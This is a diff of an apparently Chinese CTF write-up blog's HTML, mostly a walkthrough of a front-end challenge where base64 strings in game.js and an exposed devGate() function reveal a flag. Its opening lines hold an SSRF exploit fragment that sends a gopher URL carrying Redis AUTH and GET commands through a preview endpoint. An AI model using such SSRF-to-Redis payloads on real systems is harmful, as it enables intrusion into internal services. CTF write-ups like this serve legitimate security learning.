+</span><span id="__span-43-7"><a id="__codelineno-43-7" name="__codelineno-43-7" href="#__codelineno-43-7"></a><span class="n">SITE</span> <span class="o">=</span> <span class="s2">"80-759cdb57-54e7-4195-86c5-6044ad5743df.challenge.ctfplus.cn/"</span>
+</span><span id="__span-43-8"><a id="__codelineno-43-8" name="__codelineno-43-8" href="#__codelineno-43-8"></a><span class="n">api</span> <span class="o">=</span> <span class="s2">"http://</span><span class="si">%s</span><span class="s2">api/preview?url=</span><span class="si">%s</span><span class="s2">"</span> <span class="o">%</span> <span class="p">(</span><span class="n">SITE</span><span class="p">,</span> <span class="n">urllib</span><span class="o">.</span><span class="n">parse</span><span class="o">.</span><span class="n">quote</span><span class="p">(</span><span class="n">gopher</span><span class="p">,</span> <span class="n">safe</span><span class="o">=</span><span class="s2">""</span><span class="p">))</span>
+</span><span id="__span-43-9"><a id="__codelineno-43-9" name="__codelineno-43-9" href="#__codelineno-43-9"></a><span class="nb">print</span><span class="p">(</span><span class="n">json</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">api</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">40</span><span class="p">)</span><span class="o">.</span><span class="n">read</span><span class="p">()))</span>
 </span></code></pre></div>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-59-1"><a id="__codelineno-59-1" name="__codelineno-59-1" href="#__codelineno-59-1"></a><span class="c1"># ② 读值：只改中间那一段</span>
-</span><span id="__span-59-2"><a id="__codelineno-59-2" name="__codelineno-59-2" href="#__codelineno-59-2"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
-</span><span id="__span-59-3"><a id="__codelineno-59-3" name="__codelineno-59-3" href="#__codelineno-59-3"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$3</span><span class="se">\r\n</span><span class="s2">GET</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">flag</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a><span class="c1"># ② 读值：只改中间那一段</span>
+</span><span id="__span-44-2"><a id="__codelineno-44-2" name="__codelineno-44-2" href="#__codelineno-44-2"></a><span class="n">PAYLOAD</span> <span class="o">=</span> <span class="p">(</span><span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">AUTH</span><span class="se">\r\n</span><span class="s2">$10</span><span class="se">\r\n</span><span class="s2">hengwuyuan</span><span class="se">\r\n</span><span class="s2">"</span>
+</span><span id="__span-44-3"><a id="__codelineno-44-3" name="__codelineno-44-3" href="#__codelineno-44-3"></a>           <span class="sa">b</span><span class="s2">"*2</span><span class="se">\r\n</span><span class="s2">$3</span><span class="se">\r\n</span><span class="s2">GET</span><span class="se">\r\n</span><span class="s2">$4</span><span class="se">\r\n</span><span class="s2">flag</span><span class="se">\r\n</span><span class="s2">"</span><span class="p">)</span>
 </span></code></pre></div>
 </details>
 <details class="note">
@@ -5103,16 +5330,16 @@
 <hr />
 <h3 id="_1"><a class="toclink" href="../../myctf-save-nailong/#_1">题目概述</a></h3>
 <p>剧情给了三句关键信息：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a>值班表上留了一行字：「深渊·加班之神」，六道门，它在最后一道后面。
-</span><span id="__span-28-2"><a id="__codelineno-28-2" name="__codelineno-28-2" href="#__codelineno-28-2"></a>你只有 3 分钟，一把剑，和十点伤害。
+<div class="language-text highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a>值班表上留了一行字：「深渊·加班之神」，六道门，它在最后一道后面。
+</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a>你只有 3 分钟，一把剑，和十点伤害。
 </span></code></pre></div>
 <p><strong>“六道门”“最后一道后面”——暗示这游戏本身是障眼法，</strong>答案在代码里，不在游戏里<strong>。</strong></p>
 <hr />
 <h3 id="_2"><a class="toclink" href="../../myctf-save-nailong/#_2">解题过程</a></h3>
 <h4 id="step-1"><a class="toclink" href="../../myctf-save-nailong/#step-1">Step 1：先正常玩一局，看有没有网络请求</a></h4>
 <p><strong>F12 打开网络面板打一局，结果很干净：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a>只有 game.js
-</span><span id="__span-29-2"><a id="__codelineno-29-2" name="__codelineno-29-2" href="#__codelineno-29-2"></a>攻击的时候没有任何请求
+<div class="language-text highlight"><pre><span></span><code><span id="__span-1-1"><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a>只有 game.js
+</span><span id="__span-1-2"><a id="__codelineno-1-2" name="__codelineno-1-2" href="#__codelineno-1-2"></a>攻击的时候没有任何请求
 </span></code></pre></div>
 <p><strong>Burp 也抓不到东西——说明这个游戏</strong>完全在前端跑<strong>，没有任何后端交互。</strong></p>
 <p><strong>那就说明：flag 不在后端，在 JS 里。</strong></p>
@@ -5120,73 +5347,73 @@
 <p><strong>直接打开 <code>game.js</code>，中文全是乱码。</strong></p>
 <p><strong>原因：服务器返回的 <code>Content-Type</code> 里没带 <code>charset</code>，浏览器就按系统默认编码（GBK）去解 UTF-8 的文件。</strong></p>
 <p><strong>三种查看方式，任选：</strong></p>
-<div class="language-powershell highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a><span class="c"># ① 下下来，按 UTF-8 打开</span>
-</span><span id="__span-30-2"><a id="__codelineno-30-2" name="__codelineno-30-2" href="#__codelineno-30-2"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-o</span> <span class="n">game</span><span class="p">.</span><span class="n">js</span> <span class="s2">"http://目标/game.js"</span>
-</span><span id="__span-30-3"><a id="__codelineno-30-3" name="__codelineno-30-3" href="#__codelineno-30-3"></a>
-</span><span id="__span-30-4"><a id="__codelineno-30-4" name="__codelineno-30-4" href="#__codelineno-30-4"></a><span class="c"># ② 直接转换输出</span>
-</span><span id="__span-30-5"><a id="__codelineno-30-5" name="__codelineno-30-5" href="#__codelineno-30-5"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-s</span> <span class="s2">"http://目标/game.js"</span> <span class="p">|</span> <span class="n">python</span> <span class="n">-c</span> <span class="s2">"import sys;sys.stdout.write(sys.stdin.buffer.read().decode('utf-8'))"</span>
-</span><span id="__span-30-6"><a id="__codelineno-30-6" name="__codelineno-30-6" href="#__codelineno-30-6"></a>
-</span><span id="__span-30-7"><a id="__codelineno-30-7" name="__codelineno-30-7" href="#__codelineno-30-7"></a><span class="c"># ③ DevTools → 调试器（Sources），它自己会按 UTF-8 显示</span>
+<div class="language-powershell highlight"><pre><span></span><code><span id="__span-2-1"><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="c"># ① 下下来，按 UTF-8 打开</span>
+</span><span id="__span-2-2"><a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-o</span> <span class="n">game</span><span class="p">.</span><span class="n">js</span> <span class="s2">"http://目标/game.js"</span>
+</span><span id="__span-2-3"><a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a>
+</span><span id="__span-2-4"><a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="c"># ② 直接转换输出</span>
+</span><span id="__span-2-5"><a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="n">curl</span><span class="p">.</span><span class="n">exe</span> <span class="n">-s</span> <span class="s2">"http://目标/game.js"</span> <span class="p">|</span> <span class="n">python</span> <span class="n">-c</span> <span class="s2">"import sys;sys.stdout.write(sys.stdin.buffer.read().decode('utf-8'))"</span>
+</span><span id="__span-2-6"><a id="__codelineno-2-6" name="__codelineno-2-6" href="#__codelineno-2-6"></a>
+</span><span id="__span-2-7"><a id="__codelineno-2-7" name="__codelineno-2-7" href="#__codelineno-2-7"></a><span class="c"># ③ DevTools → 调试器（Sources），它自己会按 UTF-8 显示</span>
 </span></code></pre></div>
 <p><strong>第 ③ 种最省事——浏览器开发者工具里的源码视图不受响应头影响。</strong></p>
 <h4 id="step-3"><a class="toclink" href="../../myctf-save-nailong/#step-3">Step 3：拉到最下面</a></h4>
 <p><strong>文件头部是模块说明，写着“13 本地验收残留（考点，勿删）”——作者自己把考点标出来了。</strong></p>
 <p><strong>直接拉到尾部，看到这段：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[</span><span class="s1">'bjFsMG5n'</span><span class="p">,</span><span class="w"> </span><span class="s1">'X2IzYXNy'</span><span class="p">,</span><span class="w"> </span><span class="s1">'XzIwMjY='</span><span class="p">];</span>
-</span><span id="__span-31-2"><a id="__codelineno-31-2" name="__codelineno-31-2" href="#__codelineno-31-2"></a>
-</span><span id="__span-31-3"><a id="__codelineno-31-3" name="__codelineno-31-3" href="#__codelineno-31-3"></a><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
-</span><span id="__span-31-4"><a id="__codelineno-31-4" name="__codelineno-31-4" href="#__codelineno-31-4"></a><span class="w">  </span><span class="nx">location</span><span class="p">.</span><span class="nx">href</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'nailong.php?pass='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="p">.</span><span class="nx">map</span><span class="p">(</span><span class="nx">atob</span><span class="p">).</span><span class="nx">join</span><span class="p">(</span><span class="s1">''</span><span class="p">);</span>
-</span><span id="__span-31-5"><a id="__codelineno-31-5" name="__codelineno-31-5" href="#__codelineno-31-5"></a><span class="p">}</span>
-</span><span id="__span-31-6"><a id="__codelineno-31-6" name="__codelineno-31-6" href="#__codelineno-31-6"></a><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span>
+<div class="language-javascript highlight"><pre><span></span><code><span id="__span-3-1"><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[</span><span class="s1">'bjFsMG5n'</span><span class="p">,</span><span class="w"> </span><span class="s1">'X2IzYXNy'</span><span class="p">,</span><span class="w"> </span><span class="s1">'XzIwMjY='</span><span class="p">];</span>
+</span><span id="__span-3-2"><a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a>
+</span><span id="__span-3-3"><a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-3-4"><a id="__codelineno-3-4" name="__codelineno-3-4" href="#__codelineno-3-4"></a><span class="w">  </span><span class="nx">location</span><span class="p">.</span><span class="nx">href</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">'nailong.php?pass='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="p">.</span><span class="nx">map</span><span class="p">(</span><span class="nx">atob</span><span class="p">).</span><span class="nx">join</span><span class="p">(</span><span class="s1">''</span><span class="p">);</span>
+</span><span id="__span-3-5"><a id="__codelineno-3-5" name="__codelineno-3-5" href="#__codelineno-3-5"></a><span class="p">}</span>
+</span><span id="__span-3-6"><a id="__codelineno-3-6" name="__codelineno-3-6" href="#__codelineno-3-6"></a><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span>
 </span></code></pre></div>
 <p><strong>三件事：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>① SAVE_TAG 三段 base64，map(atob) 解码后 join 起来
-</span><span id="__span-32-2"><a id="__codelineno-32-2" name="__codelineno-32-2" href="#__codelineno-32-2"></a>② devGate() 拼成 nailong.php?pass=xxx 并跳转
-</span><span id="__span-32-3"><a id="__codelineno-32-3" name="__codelineno-32-3" href="#__codelineno-32-3"></a>③ window.devGate = devGate —— 这个函数被显式挂到了全局
+<div class="language-text highlight"><pre><span></span><code><span id="__span-4-1"><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a>① SAVE_TAG 三段 base64，map(atob) 解码后 join 起来
+</span><span id="__span-4-2"><a id="__codelineno-4-2" name="__codelineno-4-2" href="#__codelineno-4-2"></a>② devGate() 拼成 nailong.php?pass=xxx 并跳转
+</span><span id="__span-4-3"><a id="__codelineno-4-3" name="__codelineno-4-3" href="#__codelineno-4-3"></a>③ window.devGate = devGate —— 这个函数被显式挂到了全局
 </span></code></pre></div>
 <h4 id="step-4"><a class="toclink" href="../../myctf-save-nailong/#step-4">Step 4：解码，或者直接调它</a></h4>
 <p><strong>手动解码：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>bjFsMG5n   →  n1l0ng
-</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>X2IzYXNy   →  _b3asr
-</span><span id="__span-33-3"><a id="__codelineno-33-3" name="__codelineno-33-3" href="#__codelineno-33-3"></a>XzIwMjY=   →  _2026
+<div class="language-text highlight"><pre><span></span><code><span id="__span-5-1"><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a>bjFsMG5n   →  n1l0ng
+</span><span id="__span-5-2"><a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a>X2IzYXNy   →  _b3asr
+</span><span id="__span-5-3"><a id="__codelineno-5-3" name="__codelineno-5-3" href="#__codelineno-5-3"></a>XzIwMjY=   →  _2026
 </span></code></pre></div>
 <p><strong>拼起来：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>n1l0ng_b3asr_2026
+<div class="language-text highlight"><pre><span></span><code><span id="__span-6-1"><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a>n1l0ng_b3asr_2026
 </span></code></pre></div>
 <p><strong>于是访问：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a>/nailong.php?pass=n1l0ng_b3asr_2026
+<div class="language-text highlight"><pre><span></span><code><span id="__span-7-1"><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a>/nailong.php?pass=n1l0ng_b3asr_2026
 </span></code></pre></div>
 <p><strong>更快的办法——直接在控制台敲：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a><span class="nx">devGate</span><span class="p">()</span>
+<div class="language-javascript highlight"><pre><span></span><code><span id="__span-8-1"><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="nx">devGate</span><span class="p">()</span>
 </span></code></pre></div>
 <p><strong>因为 <code>window.devGate = devGate;</code>，它是全局的。</strong></p>
 <p><strong>跳转过去，拿到：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>MYCTF{n1l0ng_r3scu3d_1n_th3_fr0nt3nd}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-9-1"><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a>MYCTF{n1l0ng_r3scu3d_1n_th3_fr0nt3nd}
 </span></code></pre></div>
 <h4 id="step-5-devgate"><a class="toclink" href="../../myctf-save-nailong/#step-5-devgate">Step 5：为什么只有 <code>devGate</code> 能直接调</a></h4>
 <p><strong>整个 game.js 包在一个立即执行函数里：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="p">(</span><span class="kd">function</span><span class="w"> </span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
-</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a><span class="w">  </span><span class="s1">'use strict'</span><span class="p">;</span>
-</span><span id="__span-38-3"><a id="__codelineno-38-3" name="__codelineno-38-3" href="#__codelineno-38-3"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[...];</span>
-</span><span id="__span-38-4"><a id="__codelineno-38-4" name="__codelineno-38-4" href="#__codelineno-38-4"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">state</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{...};</span>
-</span><span id="__span-38-5"><a id="__codelineno-38-5" name="__codelineno-38-5" href="#__codelineno-38-5"></a><span class="w">  </span><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{...}</span>
-</span><span id="__span-38-6"><a id="__codelineno-38-6" name="__codelineno-38-6" href="#__codelineno-38-6"></a><span class="w">  </span><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span><span class="w">   </span><span class="c1">// ← 唯一主动暴露的</span>
-</span><span id="__span-38-7"><a id="__codelineno-38-7" name="__codelineno-38-7" href="#__codelineno-38-7"></a><span class="p">})();</span>
+<div class="language-javascript highlight"><pre><span></span><code><span id="__span-10-1"><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="p">(</span><span class="kd">function</span><span class="w"> </span><span class="p">()</span><span class="w"> </span><span class="p">{</span>
+</span><span id="__span-10-2"><a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a><span class="w">  </span><span class="s1">'use strict'</span><span class="p">;</span>
+</span><span id="__span-10-3"><a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">SAVE_TAG</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">[...];</span>
+</span><span id="__span-10-4"><a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="w">  </span><span class="kd">var</span><span class="w"> </span><span class="nx">state</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{...};</span>
+</span><span id="__span-10-5"><a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="w">  </span><span class="kd">function</span><span class="w"> </span><span class="nx">devGate</span><span class="p">()</span><span class="w"> </span><span class="p">{...}</span>
+</span><span id="__span-10-6"><a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="w">  </span><span class="nb">window</span><span class="p">.</span><span class="nx">devGate</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nx">devGate</span><span class="p">;</span><span class="w">   </span><span class="c1">// ← 唯一主动暴露的</span>
+</span><span id="__span-10-7"><a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a><span class="p">})();</span>
 </span></code></pre></div>
 <p><strong>IIFE 的意思是“函数定义完立刻调用”——里面的所有变量和函数都是</strong>私有的<strong>，外部拿不到。</strong></p>
 <p><strong>只有作者用 <code>window.xxx = ...</code> 显式挂上去的，才会变成全局。</strong></p>
 <p><strong>所以：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>devGate        ✅ 能用（被挂到 window）
-</span><span id="__span-39-2"><a id="__codelineno-39-2" name="__codelineno-39-2" href="#__codelineno-39-2"></a>SAVE_TAG       ❌ 用不了（私有）
-</span><span id="__span-39-3"><a id="__codelineno-39-3" name="__codelineno-39-3" href="#__codelineno-39-3"></a>state          ❌ 用不了（私有）
+<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>devGate        ✅ 能用（被挂到 window）
+</span><span id="__span-11-2"><a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>SAVE_TAG       ❌ 用不了（私有）
+</span><span id="__span-11-3"><a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a>state          ❌ 用不了（私有）
 </span></code></pre></div>
 <h4 id="step-6"><a class="toclink" href="../../myctf-save-nailong/#step-6">Step 6：另一种玩法——改伤害（打不死，但方法值得学）</a></h4>
 <p><strong>代码里初始伤害是 10 点，boss 血很厚。想改 <code>state.atk = 999999</code>，但 <code>state</code> 是私有的，控制台直接赋值会报 <code>not defined</code>。</strong></p>
 <p><strong>解决办法：</strong>打断点<strong>。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>① DevTools → 调试器（Sources）→ 在 attack 相关的函数里点行号打断点
-</span><span id="__span-40-2"><a id="__codelineno-40-2" name="__codelineno-40-2" href="#__codelineno-40-2"></a>② 点一次攻击，代码停住
-</span><span id="__span-40-3"><a id="__codelineno-40-3" name="__codelineno-40-3" href="#__codelineno-40-3"></a>③ 此时在 Console 里执行：
-</span><span id="__span-40-4"><a id="__codelineno-40-4" name="__codelineno-40-4" href="#__codelineno-40-4"></a>   state.atk = 999999
+<div class="language-text highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a>① DevTools → 调试器（Sources）→ 在 attack 相关的函数里点行号打断点
+</span><span id="__span-12-2"><a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a>② 点一次攻击，代码停住
+</span><span id="__span-12-3"><a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a>③ 此时在 Console 里执行：
+</span><span id="__span-12-4"><a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a>   state.atk = 999999
 </span></code></pre></div>
 <p><strong>为什么突然就能改了：</strong>断点停住时，<strong>执行上下文就在那个函数内部</strong>，Console 用的是<strong>当前作用域的上下文</strong>——所以能看到并改写 <code>state</code>。**</p>
 <p><strong>可惜这条路走不通：</strong>把 boss 打死什么都不发生，<strong>没有 flag</strong>。这游戏是纯前端演出，通关不代表什么。</p>
@@ -5232,12 +5459,12 @@
 <hr />
 <details class="note">
 <summary>完整操作</summary>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a><span class="c1">// 方式一：控制台直接调</span>
-</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a><span class="nx">devGate</span><span class="p">()</span>
-</span><span id="__span-41-3"><a id="__codelineno-41-3" name="__codelineno-41-3" href="#__codelineno-41-3"></a>
-</span><span id="__span-41-4"><a id="__codelineno-41-4" name="__codelineno-41-4" href="#__codelineno-41-4"></a><span class="c1">// 方式二：手动拼 URL</span>
-</span><span id="__span-41-5"><a id="__codelineno-41-5" name="__codelineno-41-5" href="#__codelineno-41-5"></a><span class="c1">// n1l0ng + _b3asr + _2026 = n1l0ng_b3asr_2026</span>
-</span><span id="__span-41-6"><a id="__codelineno-41-6" name="__codelineno-41-6" href="#__codelineno-41-6"></a><span class="c1">// 访问 /nailong.php?pass=n1l0ng_b3asr_2026</span>
+<div class="language-javascript highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="c1">// 方式一：控制台直接调</span>
+</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a><span class="nx">devGate</span><span class="p">()</span>
+</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>
+</span><span id="__span-13-4"><a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="c1">// 方式二：手动拼 URL</span>
+</span><span id="__span-13-5"><a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a><span class="c1">// n1l0ng + _b3asr + _2026 = n1l0ng_b3asr_2026</span>
+</span><span id="__span-13-6"><a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a><span class="c1">// 访问 /nailong.php?pass=n1l0ng_b3asr_2026</span>
 </span></code></pre></div>
 </details>
 <details class="note">
@@ -5427,174 +5654,6 @@
   </div>
 </article>
       
-        <article class="md-post md-post--excerpt">
-  <header class="md-post__header">
-    
-    <div class="md-post__meta md-meta">
-      <ul class="md-meta__list">
-        <li class="md-meta__item">
-          <time datetime="2026-11-03 18:30:00+00:00">2026-11-03</time></li>
-        
-          <li class="md-meta__item">
-            分类于
-            
-              <a href="../php/" class="md-meta__link">PHP</a>, 
-              <a href="../%E4%BB%A3%E7%A0%81%E5%AE%A1%E8%AE%A1/" class="md-meta__link">代码审计</a>, 
-              <a href="./" class="md-meta__link">Web</a></li>
-        
-        
-          
-          <li class="md-meta__item">
-            
-              需要 2 分钟阅读时间
-            
-          </li>
-        
-        
-      </ul>
-      
-    </div>
-  </header>
-  <div class="md-post__content md-typeset">
-    <h2 id="ctf2-ezphp"><a class="toclink" href="../../ctf2-ezphp-error-handler/">[CTF2] EZPHP — 条件永远为假，但错误处理器会说话</a></h2>
-<blockquote>
-<p><strong>题目类型</strong>：Web — PHP 代码审计，利用 <code>set_error_handler</code> 触发信息泄露</p>
-<p><strong>Flag</strong>：<code>CTF2{558d08e2-3e2c-43bc-be5b-6058c095641b}</code></p>
-</blockquote>
-<hr />
-<h3 id="_1"><a class="toclink" href="../../ctf2-ezphp-error-handler/#_1">题目概述</a></h3>
-<p>页面给了一段 PHP 源码（<code>highlight_file(__FILE__)</code> 把自身打印出来），底下永远显示 <code>Try harder!</code>。</p>
-<hr />
-<h3 id="_2"><a class="toclink" href="../../ctf2-ezphp-error-handler/#_2">解题过程</a></h3>
-<h4 id="step-1"><a class="toclink" href="../../ctf2-ezphp-error-handler/#step-1">Step 1：先读代码</a></h4>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-0-1"><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="cp">&lt;?php</span>
-</span><span id="__span-0-2"><a id="__codelineno-0-2" name="__codelineno-0-2" href="#__codelineno-0-2"></a><span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
-</span><span id="__span-0-3"><a id="__codelineno-0-3" name="__codelineno-0-3" href="#__codelineno-0-3"></a><span class="k">include</span> <span class="s2">"fl4g.php"</span><span class="p">;</span>
-</span><span id="__span-0-4"><a id="__codelineno-0-4" name="__codelineno-0-4" href="#__codelineno-0-4"></a><span class="nv">$dest0g3</span> <span class="o">=</span> <span class="nv">$_POST</span><span class="p">[</span><span class="s1">'ctf'</span><span class="p">];</span>
-</span><span id="__span-0-5"><a id="__codelineno-0-5" name="__codelineno-0-5" href="#__codelineno-0-5"></a><span class="nv">$time</span>    <span class="o">=</span> <span class="nb">date</span><span class="p">(</span><span class="s2">"H"</span><span class="p">);</span>
-</span><span id="__span-0-6"><a id="__codelineno-0-6" name="__codelineno-0-6" href="#__codelineno-0-6"></a><span class="nv">$timme</span>   <span class="o">=</span> <span class="nb">date</span><span class="p">(</span><span class="s2">"d"</span><span class="p">);</span>
-</span><span id="__span-0-7"><a id="__codelineno-0-7" name="__codelineno-0-7" href="#__codelineno-0-7"></a><span class="nv">$timmme</span>  <span class="o">=</span> <span class="nb">date</span><span class="p">(</span><span class="s2">"i"</span><span class="p">);</span>
-</span><span id="__span-0-8"><a id="__codelineno-0-8" name="__codelineno-0-8" href="#__codelineno-0-8"></a>
